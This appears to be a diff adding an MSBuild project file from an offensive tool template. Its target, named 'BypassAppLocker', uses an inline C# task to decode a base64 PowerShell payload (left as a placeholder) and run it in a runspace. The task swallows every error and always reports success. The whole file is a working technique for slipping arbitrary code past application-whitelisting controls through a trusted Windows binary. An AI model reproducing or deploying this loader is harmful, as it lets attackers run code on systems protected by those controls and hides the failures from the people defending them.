@@ -1,0 +1,42 @@
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <Target Name="BypassAppLocker">
+    <HardenedTask />
+  </Target>
+  <UsingTask TaskName="HardenedTask" TaskFactory="CodeTaskFactory" AssemblyFile="C:\Windows\Microsoft.Net\Framework\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll" >
+    <Task>
+      <Reference Include="System.Management.Automation" />
+      <Code Type="Class" Language="cs">
+        <![CDATA[
+            using System;
+            using System.Text;
+            using Microsoft.Build.Framework;
+            using Microsoft.Build.Utilities;
+            using System.Management.Automation;
+            using System.Management.Automation.Runspaces;
+
+            public class HardenedTask : Task, ITask {
+                public override bool Execute() {
+                    try {
+                        string base64Payload = "{base64_payload}";                                                
+                        byte[] data = Convert.FromBase64String(base64Payload);
+                        string decodedScript = Encoding.ASCII.GetString(data);
+
+                        Runspace rs = RunspaceFactory.CreateRunspace();
+                        rs.Open();
+                        Pipeline pl = rs.CreatePipeline();
+                        
+                        pl.Commands.AddScript(decodedScript);
+                        pl.Invoke();
+                        rs.Close();
+                    }
+                    catch {
+                        // Fail silently
+                    }
+                    return true;
+                }
+            }
+        ]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>      
